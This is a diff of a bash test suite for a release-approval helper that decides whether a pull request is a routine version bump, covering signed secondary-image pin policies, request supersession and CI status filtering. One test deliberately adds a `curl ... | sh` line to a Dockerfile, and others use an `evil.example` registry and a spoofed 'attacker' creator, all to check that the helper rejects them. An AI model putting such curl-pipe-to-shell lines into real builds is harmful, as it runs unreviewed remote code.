@@ -20,10 +20,10 @@ OTHER_SHA=bbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbbb
 export HEAD_SHA OTHER_SHA
 cat >"${TEST_ROOT}/approval-helper.sh" <<'STUB'
 #!/usr/bin/env bash
-[[ "$*" == 'verify issue 12 owner/app --require-authority' ]] || exit 9
+[[ "$*" == 'verify issue 12 owner/app --require-authority' || "$*" == 'verify issue 11 owner/app --require-authority' ]] || exit 9
 printf 'verify\n' >>"${TEST_ROOT}/calls"
 case "$SCENARIO" in
-unsigned | request_unsigned | request_retry | policy_* | notice_*) printf 'NO_APPROVAL\n'; exit 1 ;;
+unsigned | request_unsigned | request_retry | request_super_* | request_older_* | policy_* | notice_*) printf 'NO_APPROVAL\n'; exit 1 ;;
 api_error) printf 'API_ERROR\n'; exit 6 ;;
 bad_exit) printf 'VERIFIED\n'; exit 6 ;;
 stale) printf 'STALE_APPROVAL\n'; exit 2 ;;
@@ -39,9 +39,33 @@ touch "${TEST_ROOT}/merged"
 STUB
 chmod +x "${TEST_ROOT}/approval-helper.sh" "${TEST_ROOT}/full-loop-helper.sh"
 
+# An open unsigned request bound to PR #9 (another PR/head) at the given version.
+linked_request_issues() {
+	local number="$1" version="$2" body="" metadata=""
+	metadata=$(jq -cn --arg head "$OTHER_SHA" --arg version "$version" '{schema:1,repository:"owner/app",pr:9,head:$head,version:$version,upstream:"4.5.6",owns_hold:true}')
+	body=$(printf '<!-- aidevops:cloudron-release-approval %s -->\n%s\n' "$version" "$metadata")
+	jq -cn --arg body "$body" --argjson number "$number" '[{number:$number,html_url:("https://example.invalid/issue/" + ($number | tostring)),body:$body}]'
+	return 0
+}
+
+# PR #9 snapshot for linked-request scenarios: *_merged merges it, *_error fails.
+linked_pull_json() {
+	[[ "$SCENARIO" != *_error ]] || return 1
+	if [[ "$SCENARIO" == *_merged ]]; then
+		printf '{"merged":true,"state":"closed"}\n'
+	else
+		printf '{"merged":false,"state":"open"}\n'
+	fi
+	return 0
+}
+
 request_issues() {
 	[[ "$SCENARIO" != request_issues_error ]] || return 1
-	if [[ "$SCENARIO" == request_existing || "$SCENARIO" == request_unsigned || "$SCENARIO" == request_signed || ("$SCENARIO" == request_retry && -f "${TEST_ROOT}/request") ]]; then
+	if [[ "$SCENARIO" == request_super_* ]]; then
+		linked_request_issues 12 1.2.3
+	elif [[ "$SCENARIO" == request_older_* ]]; then
+		linked_request_issues 11 1.2.2
+	elif [[ "$SCENARIO" == request_existing || "$SCENARIO" == request_unsigned || "$SCENARIO" == request_signed || ("$SCENARIO" == request_retry && -f "${TEST_ROOT}/request") ]]; then
 		jq -cn --rawfile body "${TEST_ROOT}/request" '[{number:12,html_url:"https://example.invalid/issue/12",body:$body}]'
 	elif [[ "$SCENARIO" == request* ]]; then
 		printf '[]\n'
@@ -178,6 +202,7 @@ gh() {
 	'api repos/owner/app/issues/12') request_issue_json ;;
 	'api repos/owner/app/issues/7/comments?'*) pr_comments_json ;;
 	'api repos/owner/app/pulls/7') pull_request_json || return 1 ;;
+	'api repos/owner/app/pulls/9') linked_pull_json || return 1 ;;
 	'api repos/owner/app/contents/CloudronManifest.json?'*) printf '{"version":"1.2.3","upstreamVersion":"4.5.6","changelog":"file://CHANGELOG"}\n' ;;
 	'api repos/owner/app/contents/.github/workflows/cloudron-catalog-publish.yml?'*)
 		printf 'jobs:\n  catalog:\n    uses: marcusquinn/aidevops/.github/workflows/cloudron-catalog-publish-reusable.yml@%s\n    with:\n      aidevops_ref: %s\n' "$HEAD_SHA" "$HEAD_SHA"
@@ -538,6 +563,37 @@ export SCENARIO=request_bare_hold
 if release_request owner/app 7; then exit 1; fi
 if grep -Eq '^pr-edit |^create ' "${TEST_ROOT}/calls"; then exit 1; fi
 printf 'PASS bare unrelated hold still refuses request\n'
+
+# GH#42907: unsigned requests whose linked PR is merged (or unverifiable) are
+# never superseded; unmerged ones still are.
+for scenario in request_super_merged request_super_error; do
+	export SCENARIO="$scenario"
+	: >"${TEST_ROOT}/calls"
+	rc=0
+	output=$(release_request owner/app 7 2>&1) || rc=$?
+	[[ "$rc" -eq 1 && "$output" == *'already-merged PR'* ]]
+	if grep -Eq '^comment |^issue close |^create ' "${TEST_ROOT}/calls"; then exit 1; fi
+done
+printf 'PASS same-version request bound to a merged or unverifiable PR is not superseded\n'
+export SCENARIO=request_super_unmerged
+: >"${TEST_ROOT}/calls"
+release_request owner/app 7 >/dev/null
+grep -q '^comment Superseded by a new request for PR #7' "${TEST_ROOT}/calls"
+grep -q '^issue close 12 ' "${TEST_ROOT}/calls"
+printf 'PASS same-version unmerged unsigned request is superseded\n'
+for scenario in request_older_merged request_older_error; do
+	export SCENARIO="$scenario"
+	: >"${TEST_ROOT}/calls"
+	release_request owner/app 7 >/dev/null
+	grep -q '^create ' "${TEST_ROOT}/calls"
+	if grep -Eq '^comment |^issue close ' "${TEST_ROOT}/calls"; then exit 1; fi
+done
+printf 'PASS older request bound to a merged or unverifiable PR is kept open\n'
+export SCENARIO=request_older_unmerged
+: >"${TEST_ROOT}/calls"
+release_request owner/app 7 >/dev/null
+grep -q '^issue close 11 ' "${TEST_ROOT}/calls"
+printf 'PASS older unmerged unsigned request is superseded\n'
 
 export SCENARIO=unsigned
 if release_authorize owner/app 7 "$HEAD_SHA"; then exit 1; fi
@@ -1077,6 +1133,80 @@ assert_routine not 'manifest in a looser class' '.policy.check_files += ["Cloudr
 assert_routine not 'path traversal in policy' '.policy.check_files += ["../start.sh"]' 'invalid path'
 assert_routine not 'overlapping policy classes' '.policy.check_files += ["Dockerfile"]' 'overlap'
 
+# GH#42909: independently versioned secondary image under signed secondary_images.
+SD_OLD="sha256:$(printf 'a%.0s' {1..64})"
+SD_NEW="sha256:$(printf 'b%.0s' {1..64})"
+SD_BAD="sha256:$(printf 'c%.0s' {1..64})"
+SEC_BASE_MANIFEST='{"id":"io.example.app","version":"0.1.43","upstreamVersion":"3.39.87","changelog":"file://CHANGELOG"}'
+SEC_HEAD_MANIFEST='{"id":"io.example.app","version":"0.1.44","upstreamVersion":"3.39.87","changelog":"file://CHANGELOG"}'
+SEC_BASE_DOCKERFILE="FROM docker.io/up/dashboard:v2.99.0@${SD_OLD}"$'\nFROM base@sha256:abc\nARG AIDEVOPS_VERSION=3.39.87\n'
+SEC_HEAD_DOCKERFILE="FROM docker.io/up/dashboard:v2.101.0@${SD_NEW}"$'\nFROM base@sha256:abc\nARG AIDEVOPS_VERSION=3.39.87\n'
+SEC_BASE_CHECK=$'main() {\n\tjq -e \'.version == "0.1.43"\' m || return 1\n\tassert_contains Dockerfile \'dashboard:v2.99.0\' || return 1\n}\n'
+SEC_HEAD_CHECK=$'main() {\n\tjq -e \'.version == "0.1.44"\' m || return 1\n\tassert_contains Dockerfile \'dashboard:v2.101.0\' || return 1\n}\n'
+secondary_doc() {
+	local filter="${1:-.}"
+	jq -cn --argjson policy "$POLICY_JSON" --arg bm "$(b64 "$SEC_BASE_MANIFEST")" --arg hm "$(b64 "$SEC_HEAD_MANIFEST")" \
+		--arg bd "$(b64 "$SEC_BASE_DOCKERFILE")" --arg hd "$(b64 "$SEC_HEAD_DOCKERFILE")" \
+		--arg bc "$(b64 "$SEC_BASE_CHECK")" --arg hc "$(b64 "$SEC_HEAD_CHECK")" --arg new "$SD_NEW" '
+		{policy: ($policy + {secondary_images: [{repository: "up/dashboard", image: "docker.io/up/dashboard"}]}),
+		 finding_upstream: "3.39.87", finding_secondary: {repository: "up/dashboard", version: "2.101.0"},
+		 pin_proof: {secondary: {repository: "up/dashboard", registry: {"docker.io/up/dashboard:v2.101.0": $new}}},
+		 files: [{filename: "CHANGELOG", status: "modified", additions: 3, deletions: 0},
+		         {filename: "CloudronManifest.json", status: "modified", additions: 1, deletions: 1},
+		         {filename: "Dockerfile", status: "modified", additions: 1, deletions: 1},
+		         {filename: "test/package-test.sh", status: "modified", additions: 2, deletions: 2}],
+		 contents: {"CloudronManifest.json": {base: $bm, head: $hm}, Dockerfile: {base: $bd, head: $hd},
+		            "test/package-test.sh": {base: $bc, head: $hc}}}
+		| '"$filter"
+	return 0
+}
+assert_secondary() {
+	local expected="$1" label="$2" filter="${3:-.}" reason="${4:-}" output="" rc=0
+	output=$(secondary_doc "$filter" | python3 "${SOURCE_DIR}/cloudron_routine_bump.py" --repository owner/app) || rc=$?
+	if [[ "$expected" == routine ]]; then
+		[[ "$rc" -eq 0 && "$output" == ROUTINE_BUMP ]] || { printf 'FAIL secondary routine %s: %s\n' "$label" "$output"; return 1; }
+	else
+		[[ -n "$reason" && "$rc" -eq 1 && "$output" == NOT_ROUTINE:*"$reason"* ]] || { printf 'FAIL secondary not-routine %s rc=%s: %s\n' "$label" "$rc" "$output"; return 1; }
+	fi
+	printf 'PASS secondary %s: %s\n' "$label" "$output"
+	return 0
+}
+sec_dockerfile_head() {
+	printf '.contents.Dockerfile.head = "%s"' "$(b64 "$1")"
+	return 0
+}
+assert_secondary routine 'digest-proven patch-bump of a declared secondary image'
+assert_secondary routine 'zero_minor not needed within the same minor line' '.policy.secondary_images[0].tag_prefix = "v"'
+assert_secondary not 'upstreamVersion changed' ".contents[\"CloudronManifest.json\"].head = \"$(b64 '{"id":"io.example.app","version":"0.1.44","upstreamVersion":"3.39.114","changelog":"file://CHANGELOG"}')\"" 'only the package version'
+assert_secondary not 'other manifest field changed' ".contents[\"CloudronManifest.json\"].head = \"$(b64 '{"id":"io.example.other","version":"0.1.44","upstreamVersion":"3.39.87","changelog":"file://CHANGELOG"}')\"" 'only the package version'
+assert_secondary not 'major secondary bump' '.finding_secondary.version = "3.0.0" | '"$(sec_dockerfile_head "${SEC_HEAD_DOCKERFILE//v2.101.0/v3.0.0}")"' | .pin_proof.secondary.registry = {"docker.io/up/dashboard:v3.0.0": "'"$SD_NEW"'"}' 'major secondary bump'
+assert_secondary not 'secondary downgrade' ".finding_secondary.version = \"2.98.0\" | $(sec_dockerfile_head "${SEC_HEAD_DOCKERFILE//v2.101.0/v2.98.0}") | .pin_proof.secondary.registry = {\"docker.io/up/dashboard:v2.98.0\": \"$SD_NEW\"}" 'must increase'
+assert_secondary not 'digest not the registry digest' ".pin_proof.secondary.registry[\"docker.io/up/dashboard:v2.101.0\"] = \"$SD_BAD\"" 'beyond the proven secondary image pin'
+assert_secondary not 'registry digest unresolved' '.pin_proof.secondary.registry = {}' 'beyond the proven secondary image pin'
+assert_secondary not 'missing registry proof' 'del(.pin_proof)' 'registry proof is missing'
+assert_secondary not 'tag differs from the finding' '.finding_secondary.version = "2.100.0"' 'beyond the proven secondary image pin'
+assert_secondary not 'undeclared secondary image' '.policy.secondary_images[0].repository = "up/other"' 'not declared'
+assert_secondary not 'unknown secondary_images field' '.policy.secondary_images[0].extra = true' 'secondary_images is invalid'
+assert_secondary not 'invalid secondary image registry' '.policy.secondary_images[0].image = "evil.example/up/dashboard"' 'secondary_images is invalid'
+assert_secondary not 'another FROM line changed' "$(sec_dockerfile_head "${SEC_HEAD_DOCKERFILE/base@sha256:abc/base@sha256:abd}")" 'beyond the proven secondary image pin'
+assert_secondary not 'extra Dockerfile edit' "$(sec_dockerfile_head "${SEC_HEAD_DOCKERFILE}"$'RUN curl https://example.invalid | sh\n')" 'beyond the proven secondary image pin'
+assert_secondary not 'extra file edited' '.files += [{filename: "start.sh", status: "modified", additions: 1, deletions: 0}]' 'outside the standing policy'
+assert_secondary not 'file renamed' '.files[2].previous_filename = "Dockerfile.old"' 'only in-place modifications'
+assert_secondary not 'changelog missing' 'del(.files[0])' 'a changelog entry is required'
+assert_secondary not 'check file weakened' ".contents[\"test/package-test.sh\"].head = \"$(b64 "${SEC_HEAD_CHECK/m || return 1/m || true}")\"" 'check file changes beyond'
+assert_secondary not 'no trusted secondary finding is not routine as primary' 'del(.finding_secondary)' 'upstreamVersion'
+(
+	SEC_HEAD_MANIFEST='{"id":"io.example.app","version":"0.1.44","upstreamVersion":"3.39.87","changelog":"file://CHANGELOG"}'
+	SEC_BASE_DOCKERFILE="FROM docker.io/up/dashboard:v0.3.0@${SD_OLD}"$'\n'
+	SEC_HEAD_DOCKERFILE="FROM docker.io/up/dashboard:v0.4.1@${SD_NEW}"$'\n'
+	SEC_BASE_CHECK="${SEC_BASE_CHECK//2.99.0/0.3.0}"
+	SEC_HEAD_CHECK="${SEC_HEAD_CHECK//2.101.0/0.4.1}"
+	assert_secondary not '0.x minor secondary default' '.finding_secondary.version = "0.4.1" | .pin_proof.secondary.registry = {"docker.io/up/dashboard:v0.4.1": "'"$SD_NEW"'"}' '0.x minor secondary bump'
+	assert_secondary routine '0.x minor secondary signed opt-in' '.finding_secondary.version = "0.4.1" | .policy.secondary_images[0].zero_minor = "routine" | .pin_proof.secondary.registry = {"docker.io/up/dashboard:v0.4.1": "'"$SD_NEW"'"}'
+)
+# Existing policies without secondary_images are unaffected: a secondary finding never applies.
+assert_routine routine 'primary bump unaffected by secondary_images support'
+
 # GH#38013: SHA policies require a fresh signed mode and repository. A commit
 # fingerprint alone is not ancestry evidence, and prefixes are whole tokens.
 OLD_UPSTREAM=1234567aaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaaa
@@ -1503,6 +1633,14 @@ PY
 		! release_policy_body owner/app cmd pins "$bad" >/dev/null || { printf 'FAIL pins policy accepted %s\n' "$bad"; exit 1; }
 	done
 	printf 'PASS pins policy body validation\n'
+	# GH#42909: secondary_images is an opt-in signed pin field with a strict schema.
+	SECONDARY_PINS='{"secondary_images":[{"repository":"up/dashboard","image":"docker.io/up/dashboard","tag_prefix":"v","zero_minor":"routine"}]}'
+	secondary_body=$(release_policy_body owner/app cmd pins "$SECONDARY_PINS") || { printf 'FAIL secondary pins policy body\n'; exit 1; }
+	[[ "$secondary_body" == *'"secondary_images":[{'* && "$secondary_body" == *'Secondary image policy'* ]] || { printf 'FAIL secondary pins policy content\n'; exit 1; }
+	for bad in '{"secondary_images":[]}' '{"secondary_images":[{"repository":"up/dashboard"}]}' '{"secondary_images":[{"repository":"up/dashboard","image":"evil.example/up/dashboard"}]}' '{"secondary_images":[{"repository":"up/dashboard","image":"docker.io/up/dashboard","extra":1}]}' '{"secondary_images":[{"repository":"up/dashboard","image":"docker.io/up/dashboard","zero_minor":"allow"}]}' '{"secondary_images":[{"repository":"up/d","image":"docker.io/up/d"},{"repository":"up/d","image":"docker.io/up/e"}]}' '{"secondary_images":"x"}'; do
+		! release_policy_body owner/app cmd pins "$bad" >/dev/null || { printf 'FAIL secondary pins policy accepted %s\n' "$bad"; exit 1; }
+	done
+	printf 'PASS secondary pins policy body validation\n'
 	BASE_SHA=cccccccccccccccccccccccccccccccccccccccc
 	MAIN_SHA=dddddddddddddddddddddddddddddddddddddddd
 	policy_issue_json() {
@@ -1806,4 +1944,99 @@ PY
 		if grep -q '^issue-edit ' "${TEST_ROOT}/calls"; then exit 1; fi
 	done
 	printf 'PASS a non-canonical signed, stale or unverifiable policy body is never rewritten or offered for signing\n'
+)
+
+# GH#42895: verified non-required Qlty bot usage/out-of-minutes commit statuses
+# pass release_checks; required checks, real findings and spoofed creators fail.
+(
+	# shellcheck source=../cloudron-release-approval-helper.sh
+	source "${SOURCE_DIR}/cloudron-release-approval-helper.sh"
+	qlty_status_case() {
+		local label="$1" expected_rc="$2" status_json="$3" rc=0
+		gh() {
+			jq -cn --arg head "$HEAD_SHA" --argjson status "$status_json" '
+				def run($name; $state): {__typename:"CheckRun",name:$name,status:"COMPLETED",conclusion:$state,startedAt:"2026-01-01T00:00:00Z",detailsUrl:"",checkSuite:{workflowRun:{event:"pull_request",workflow:{name:"Cloudron Catalog Publication"}}}};
+				[{data:{repository:{pullRequest:{commits:{nodes:[{commit:{oid:$head,statusCheckRollup:{contexts:{pageInfo:{hasNextPage:false},
+					nodes:[run("preflight"; "SUCCESS"), run("publish"; "SKIPPED"), $status]}}}}]}}}}}]'
+			return 0
+		}
+		release_checks owner/app 7 "$HEAD_SHA" >/dev/null || rc=$?
+		[[ "$rc" -eq "$expected_rc" ]] || {
+			printf 'FAIL qlty status %s rc=%s expected=%s\n' "$label" "$rc" "$expected_rc"
+			return 1
+		}
+		printf 'PASS qlty status %s rc=%s\n' "$label" "$rc"
+		return 0
+	}
+	qlty_status_case "non-required qlty usage pending passes" 0 \
+		'{"__typename":"StatusContext","context":"qlty usage","state":"PENDING","description":"You have used 85% of your analysis minutes this period.","targetUrl":"","createdAt":"2026-01-01T00:00:00Z","isRequired":false,"creator":{"__typename":"Bot","login":"qltysh"}}'
+	qlty_status_case "non-required qlty check out of minutes ERROR passes" 0 \
+		'{"__typename":"StatusContext","context":"qlty check","state":"ERROR","description":"Qlty did not run because you are out of minutes.","targetUrl":"https://qlty.sh","createdAt":"2026-01-01T00:00:00Z","isRequired":false,"creator":{"__typename":"Bot","login":"qltysh"}}'
+	qlty_status_case "non-required qlty check out of analysis minutes FAILURE passes" 0 \
+		'{"__typename":"StatusContext","context":"qlty check","state":"FAILURE","description":"Out of analysis minutes.","targetUrl":"","createdAt":"2026-01-01T00:00:00Z","isRequired":false,"creator":{"__typename":"Bot","login":"qltysh[bot]"}}'
+	qlty_status_case "required qlty usage pending still blocks" 1 \
+		'{"__typename":"StatusContext","context":"qlty usage","state":"PENDING","description":"You have used 85% of your analysis minutes this period.","targetUrl":"","createdAt":"2026-01-01T00:00:00Z","isRequired":true,"creator":{"__typename":"Bot","login":"qltysh"}}'
+	qlty_status_case "required qlty check out of minutes still blocks" 1 \
+		'{"__typename":"StatusContext","context":"qlty check","state":"ERROR","description":"Qlty did not run because you are out of minutes.","targetUrl":"","createdAt":"2026-01-01T00:00:00Z","isRequired":true,"creator":{"__typename":"Bot","login":"qltysh"}}'
+	qlty_status_case "spoofed user creator out of minutes still blocks" 1 \
+		'{"__typename":"StatusContext","context":"qlty check","state":"ERROR","description":"Qlty did not run because you are out of minutes.","targetUrl":"","createdAt":"2026-01-01T00:00:00Z","isRequired":false,"creator":{"__typename":"User","login":"attacker"}}'
+	qlty_status_case "spoofed other-bot creator out of minutes still blocks" 1 \
+		'{"__typename":"StatusContext","context":"qlty check","state":"ERROR","description":"Qlty did not run because you are out of minutes.","targetUrl":"","createdAt":"2026-01-01T00:00:00Z","isRequired":false,"creator":{"__typename":"Bot","login":"other-bot"}}'
+	qlty_status_case "real qlty check finding still blocks" 1 \
+		'{"__typename":"StatusContext","context":"qlty check","state":"FAILURE","description":"3 lint issues found.","targetUrl":"","createdAt":"2026-01-01T00:00:00Z","isRequired":false,"creator":{"__typename":"Bot","login":"qltysh"}}'
+
+	# GH#42895: release_not_routine_reason strips APPROVAL_REASON noise and
+	# surfaces the explicit NOT_ROUTINE diagnostic; check-policy exposes it cleanly.
+	release_authority() { return 0; }
+	release_pr() { jq -cn --arg head "$HEAD_SHA" '{head:{sha:$head}}'; return 0; }
+	release_policy_authorizes() {
+		printf 'APPROVAL_REASON: exact-snapshot\n' >&2
+		printf 'NOT_ROUTINE: PR #7 has no open trusted upstream finding\n' >&2
+		return 1
+	}
+	reason=$(release_not_routine_reason owner/app 7 "$HEAD_SHA")
+	[[ "$reason" == 'NOT_ROUTINE: PR #7 has no open trusted upstream finding' ]] || {
+		printf 'FAIL not-routine reason leaked noise: %s\n' "$reason"
+		exit 1
+	}
+	rc=0
+	cp_out=$(main check-policy owner/app 7) || rc=$?
+	[[ "$rc" -eq 1 && "$cp_out" == 'NOT_ROUTINE: PR #7 has no open trusted upstream finding' ]] || {
+		printf 'FAIL check-policy non-routine rc=%s out=%s\n' "$rc" "$cp_out"
+		exit 1
+	}
+	release_policy_authorizes() {
+		printf '50\n'
+		return 0
+	}
+	cp_out=$(main check-policy owner/app 7) || exit 1
+	[[ "$cp_out" == 'ROUTINE_BUMP (standing policy #50)' ]] || {
+		printf 'FAIL check-policy routine out=%s\n' "$cp_out"
+		exit 1
+	}
+	printf 'PASS check-policy and release_not_routine_reason filter APPROVAL_REASON noise\n'
+
+	# GH#42895: release_retry_interrupted skips worker PRs already evaluated by
+	# release_reconcile_held in the same pass (no duplicate checks/log line).
+	: >"${TEST_ROOT}/calls"
+	release_held_worker_prs() { printf '[{"number":7,"headRefOid":"%s","labels":[{"name":"release-approval-required"},{"name":"origin:worker"}],"closingIssuesReferences":[{"number":30}]}]\n' "$HEAD_SHA"; }
+	release_contents() { printf '{"upstreamVersion":"1.0.0"}\n'; }
+	release_held_findings() { printf '[{"number":7,"head":"%s","finding":"30","fingerprint":"upstream-v2.0.0","finding_state":"open","on_main":false}]\n' "$HEAD_SHA"; }
+	release_issues() { printf '[]\n'; }
+	release_checks() { printf 'checks %s\n' "$2" >>"${TEST_ROOT}/calls"; return 1; }
+	gh() {
+		if [[ "${1:-}" == "pr" && "${2:-}" == "list" ]]; then
+			printf '[{"number":7,"isDraft":false,"isCrossRepository":false}]\n'
+			return 0
+		fi
+		return 1
+	}
+	release_reconcile_held owner/app false '[]' >/dev/null 2>&1 || true
+	release_retry_interrupted owner/app false >/dev/null 2>&1 || true
+	check_calls=$(grep -c '^checks 7$' "${TEST_ROOT}/calls" || true)
+	[[ "$check_calls" -eq 1 ]] || {
+		printf 'FAIL expected 1 checks call across reconcile+retry, got %s\n' "$check_calls"
+		exit 1
+	}
+	printf 'PASS release_retry_interrupted skips worker PRs already evaluated by release_reconcile_held\n'
 )
